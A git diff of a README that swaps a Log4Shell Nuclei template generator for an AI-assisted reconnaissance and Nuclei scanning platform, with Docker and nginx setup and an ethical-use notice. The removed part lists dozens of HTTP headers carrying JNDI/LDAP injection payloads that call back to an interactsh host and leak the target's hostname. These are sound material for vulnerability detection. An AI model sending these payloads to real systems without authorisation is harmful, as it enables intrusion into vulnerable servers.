@@ -1,91 +1,152 @@
-# Generate nuclei template for log4shell(log4j) detection from a header file
+# Technieum Nuclei Scanner
 
-header list taken from:
-`https://github.com/fullhunt/log4j-scan/blob/master/headers-large.txt`
-check for updates:
+AI-assisted vulnerability reconnaissance platform. Runs a multi-phase pipeline:
+subdomain enumeration → port scanning → endpoint crawling → AI template selection → Nuclei scan → AI triage → deduplicated findings.
 
-##Instalation
+---
+
+## Quick Start (Docker — recommended)
+
+```bash
+git clone https://github.com/thompson005/nuclei-scanner.git
+cd nuclei-scanner
+
+# Copy and fill in your config
+cp technieum-recon/.env.example technieum-recon/.env
+# At minimum set: OPENAI_API_KEY and SECRET_KEY
+
+# Build and start (takes ~5-10 min on first build — compiling Go tools)
+docker compose up --build -d
+
+# Pull latest nuclei templates (run once after first boot)
+docker compose exec app nuclei -update-templates -ud /app/templates
+```
+
+Open **http://localhost:5000** in your browser.
+
+> **Security warning:** This scanner can target any public domain. Never expose the UI to the public internet without enabling authentication (`BASIC_AUTH_USER` + `BASIC_AUTH_PASS` in `.env`) or placing the app behind a VPN / authenticated reverse proxy.
+
+---
+
+## Configuration
+
+```bash
+cp technieum-recon/.env.example technieum-recon/.env
+```
+
+| Variable | Required | Description |
+|---|---|---|
+| `OPENAI_API_KEY` | **Yes** | OpenAI key for AI template selection and finding triage |
+| `SECRET_KEY` | **Yes** | Flask session secret — generate: `python -c "import secrets; print(secrets.token_hex(32))"` |
+| `BASIC_AUTH_USER` | Recommended | Username for HTTP Basic Auth (leave blank to disable) |
+| `BASIC_AUTH_PASS` | Recommended | Password for HTTP Basic Auth |
+| `NUCLEI_TEMPLATES_DIR` | No | Path to nuclei templates (default: `/app/templates` in Docker) |
+| `OPENAI_MODEL` | No | OpenAI model to use (default: `gpt-4o-mini`) |
+| `NUCLEI_USE_ALL_TEMPLATES` | No | `1` = scan with all templates without AI filtering (heavy) |
+| `NUCLEI_MAX_TARGETS` | No | Cap URLs sent to nuclei per scan (default: `5000`) |
+| `FLASK_DEBUG` | No | `1` for development hot-reload (default: `0`) |
+
+See `technieum-recon/.env.example` for all available options.
+
+---
+
+## Local Development (without Docker)
+
+**Prerequisites:** Python 3.11+, and the recon tools (nuclei, httpx, naabu, subfinder) in PATH.
+
+```bash
+cd technieum-recon
+pip install -r requirements.txt
+cp .env.example .env   # fill in values
+python app.py
+```
+
+Runs on http://localhost:5000 using Flask's built-in dev server.
+
+---
+
+## Production Deployment (Linux VPS)
+
+### With Docker Compose
+
+```bash
+# On your server
+git clone https://github.com/thompson005/nuclei-scanner.git
+cd nuclei-scanner
+cp technieum-recon/.env.example technieum-recon/.env
+# edit .env — set OPENAI_API_KEY, SECRET_KEY, BASIC_AUTH_USER, BASIC_AUTH_PASS
+
+docker compose up -d --build
+
+# One-time: download nuclei templates into the persistent volume
+docker compose exec app nuclei -update-templates -ud /app/templates
+
+# View logs
+docker compose logs -f app
+```
+
+### Behind nginx (HTTPS)
+
+```nginx
+server {
+    listen 443 ssl;
+    server_name your-domain.com;
+
+    # SSL config (certbot --nginx will fill this in)
+    ssl_certificate     /etc/letsencrypt/live/your-domain.com/fullchain.pem;
+    ssl_certificate_key /etc/letsencrypt/live/your-domain.com/privkey.pem;
+
+    location / {
+        proxy_pass         http://127.0.0.1:5000;
+        proxy_set_header   Host $host;
+        proxy_set_header   X-Real-IP $remote_addr;
+        proxy_buffering    off;       # required for SSE log streaming
+        proxy_read_timeout 3600s;     # scans can run for hours
+    }
+}
+```
+
+Set up with: `sudo certbot --nginx -d your-domain.com`
+
+---
+
+## Scan Pipeline
 
 ```
-git clone https://github.com/SirAppSec/nuclei-template-generator-log4j.git
-pip install unidecode #for slugification
+Phase 1  Subdomain discovery    subfinder, assetfinder  (+ amass/chaos in deep mode)
+Phase 2  Live host probing       httpx, naabu port scan  (+ katana/gau/waybackurls in deep mode)
+Phase 3  AI template selection   OpenAI picks nuclei tags from detected technologies
+Phase 4  Target aggregation      Merges all discovered URLs
+Phase 5  Nuclei scan             nuclei runs against all targets with selected templates
+Phase 6  AI triage               OpenAI validates each finding, filters false positives
+Phase 7  Storage                 Deduplicated findings stored in SQLite
 ```
 
-Usage:
-```
-python3 gen.py -f headers-small.txt -o headers.txt
-```
+**Scan modes:**
+- **Quick** — href scraper only. Skips heavy crawlers. ~15–40 min.
+- **Deep** — full crawl with Katana + GAU + Waybackurls. ~60–120 min.
 
-Example Output:
-```
-Referer: ${jndi:ldap://${hostName}.referer.{{interactsh-url}}}
-X-Api-Version: ${jndi:ldap://${hostName}.xapiversion.{{interactsh-url}}}
-Accept-Charset: ${jndi:ldap://${hostName}.acceptcharset.{{interactsh-url}}}
-Accept-Datetime: ${jndi:ldap://${hostName}.acceptdatetime.{{interactsh-url}}}
-Accept-Encoding: ${jndi:ldap://${hostName}.acceptencoding.{{interactsh-url}}}
-Accept-Language: ${jndi:ldap://${hostName}.acceptlanguage.{{interactsh-url}}}
-Cookie: ${jndi:ldap://${hostName}.cookie.{{interactsh-url}}}
-Forwarded: ${jndi:ldap://${hostName}.forwarded.{{interactsh-url}}}
-Forwarded-For: ${jndi:ldap://${hostName}.forwardedfor.{{interactsh-url}}}
-Forwarded-For-Ip: ${jndi:ldap://${hostName}.forwardedforip.{{interactsh-url}}}
-Forwarded-Proto: ${jndi:ldap://${hostName}.forwardedproto.{{interactsh-url}}}
-From: ${jndi:ldap://${hostName}.from.{{interactsh-url}}}
-TE: ${jndi:ldap://${hostName}.te.{{interactsh-url}}}
-True-Client-IP: ${jndi:ldap://${hostName}.trueclientip.{{interactsh-url}}}
-Upgrade: ${jndi:ldap://${hostName}.upgrade.{{interactsh-url}}}
-User-Agent: ${jndi:ldap://${hostName}.useragent.{{interactsh-url}}}
-Via: ${jndi:ldap://${hostName}.via.{{interactsh-url}}}
-Warning: ${jndi:ldap://${hostName}.warning.{{interactsh-url}}}
-X-Api-Version: ${jndi:ldap://${hostName}.xapiversion.{{interactsh-url}}}
-Max-Forwards: ${jndi:ldap://${hostName}.maxforwards.{{interactsh-url}}}
-Origin: ${jndi:ldap://${hostName}.origin.{{interactsh-url}}}
-Pragma: ${jndi:ldap://${hostName}.pragma.{{interactsh-url}}}
-DNT: ${jndi:ldap://${hostName}.dnt.{{interactsh-url}}}
-Cache-Control: ${jndi:ldap://${hostName}.cachecontrol.{{interactsh-url}}}
-X-Att-Deviceid: ${jndi:ldap://${hostName}.xattdeviceid.{{interactsh-url}}}
-X-ATT-DeviceId: ${jndi:ldap://${hostName}.xattdeviceid.{{interactsh-url}}}
-X-Correlation-ID: ${jndi:ldap://${hostName}.xcorrelationid.{{interactsh-url}}}
-X-Csrf-Token: ${jndi:ldap://${hostName}.xcsrftoken.{{interactsh-url}}}
-X-CSRFToken: ${jndi:ldap://${hostName}.xcsrftoken.{{interactsh-url}}}
-X-Do-Not-Track: ${jndi:ldap://${hostName}.xdonottrack.{{interactsh-url}}}
-X-Foo: ${jndi:ldap://${hostName}.xfoo.{{interactsh-url}}}
-X-Foo-Bar: ${jndi:ldap://${hostName}.xfoobar.{{interactsh-url}}}
-X-Forwarded: ${jndi:ldap://${hostName}.xforwarded.{{interactsh-url}}}
-X-Forwarded-By: ${jndi:ldap://${hostName}.xforwardedby.{{interactsh-url}}}
-X-Forwarded-For: ${jndi:ldap://${hostName}.xforwardedfor.{{interactsh-url}}}
-X-Forwarded-For-Original: ${jndi:ldap://${hostName}.xforwardedfororiginal.{{interactsh-url}}}
-X-Forwarded-Host: ${jndi:ldap://${hostName}.xforwardedhost.{{interactsh-url}}}
-X-Forwarded-Port: ${jndi:ldap://${hostName}.xforwardedport.{{interactsh-url}}}
-X-Forwarded-Proto: ${jndi:ldap://${hostName}.xforwardedproto.{{interactsh-url}}}
-X-Forwarded-Protocol: ${jndi:ldap://${hostName}.xforwardedprotocol.{{interactsh-url}}}
-X-Forwarded-Scheme: ${jndi:ldap://${hostName}.xforwardedscheme.{{interactsh-url}}}
-X-Forwarded-Server: ${jndi:ldap://${hostName}.xforwardedserver.{{interactsh-url}}}
-X-Forwarded-Ssl: ${jndi:ldap://${hostName}.xforwardedssl.{{interactsh-url}}}
-X-Forwarder-For: ${jndi:ldap://${hostName}.xforwarderfor.{{interactsh-url}}}
-X-Forward-For: ${jndi:ldap://${hostName}.xforwardfor.{{interactsh-url}}}
-X-Forward-Proto: ${jndi:ldap://${hostName}.xforwardproto.{{interactsh-url}}}
-X-Frame-Options: ${jndi:ldap://${hostName}.xframeoptions.{{interactsh-url}}}
-X-From: ${jndi:ldap://${hostName}.xfrom.{{interactsh-url}}}
-X-Geoip-Country: ${jndi:ldap://${hostName}.xgeoipcountry.{{interactsh-url}}}
-X-Http-Destinationurl: ${jndi:ldap://${hostName}.xhttpdestinationurl.{{interactsh-url}}}
-X-Http-Host-Override: ${jndi:ldap://${hostName}.xhttphostoverride.{{interactsh-url}}}
-X-Http-Method: ${jndi:ldap://${hostName}.xhttpmethod.{{interactsh-url}}}
-X-Http-Method-Override: ${jndi:ldap://${hostName}.xhttpmethodoverride.{{interactsh-url}}}
-X-HTTP-Method-Override: ${jndi:ldap://${hostName}.xhttpmethodoverride.{{interactsh-url}}}
-X-Http-Path-Override: ${jndi:ldap://${hostName}.xhttppathoverride.{{interactsh-url}}}
-X-Https: ${jndi:ldap://${hostName}.xhttps.{{interactsh-url}}}
-X-Htx-Agent: ${jndi:ldap://${hostName}.xhtxagent.{{interactsh-url}}}
-X-Hub-Signature: ${jndi:ldap://${hostName}.xhubsignature.{{interactsh-url}}}
-X-If-Unmodified-Since: ${jndi:ldap://${hostName}.xifunmodifiedsince.{{interactsh-url}}}
-X-Imbo-Test-Config: ${jndi:ldap://${hostName}.ximbotestconfig.{{interactsh-url}}}
-X-Insight: ${jndi:ldap://${hostName}.xinsight.{{interactsh-url}}}
-X-Ip: ${jndi:ldap://${hostName}.xip.{{interactsh-url}}}
-X-Ip-Trail: ${jndi:ldap://${hostName}.xiptrail.{{interactsh-url}}}
-X-ProxyUser-Ip: ${jndi:ldap://${hostName}.xproxyuserip.{{interactsh-url}}}
-X-Requested-With: ${jndi:ldap://${hostName}.xrequestedwith.{{interactsh-url}}}
-X-Request-ID: ${jndi:ldap://${hostName}.xrequestid.{{interactsh-url}}}
-X-UIDH: ${jndi:ldap://${hostName}.xuidh.{{interactsh-url}}}
-X-Wap-Profile: ${jndi:ldap://${hostName}.xwapprofile.{{interactsh-url}}}
-X-XSRF-TOKE: ${jndi:ldap://${hostName}.xxsrftoken.{{interactsh-url}}}
+---
 
-```
+## Recon Tools Included
+
+| Tool | Purpose |
+|---|---|
+| [nuclei](https://github.com/projectdiscovery/nuclei) | Vulnerability scanning |
+| [httpx](https://github.com/projectdiscovery/httpx) | HTTP probing |
+| [naabu](https://github.com/projectdiscovery/naabu) | Port scanning |
+| [subfinder](https://github.com/projectdiscovery/subfinder) | Subdomain enumeration |
+| [katana](https://github.com/projectdiscovery/katana) | Web crawler (deep mode) |
+| [gau](https://github.com/lc/gau) | URL archive crawling (deep mode) |
+| [waybackurls](https://github.com/tomnomnom/waybackurls) | Wayback Machine URLs (deep mode) |
+| nmap | Service and version detection |
+
+All tools are pre-installed in the Docker image.
+
+---
+
+## Important Notes
+
+- **Single worker only:** Gunicorn runs with `--workers 1 --threads 8`. The app uses in-process state (scan semaphore, SSE log queues) that is not safe across multiple workers. Do not override this.
+- **Persistent data:** Docker Compose mounts named volumes for `reports/`, the SQLite DB, and `templates/`. Scan history survives container restarts.
+- **Ethical use:** Only scan domains you own or have explicit written authorisation to test.
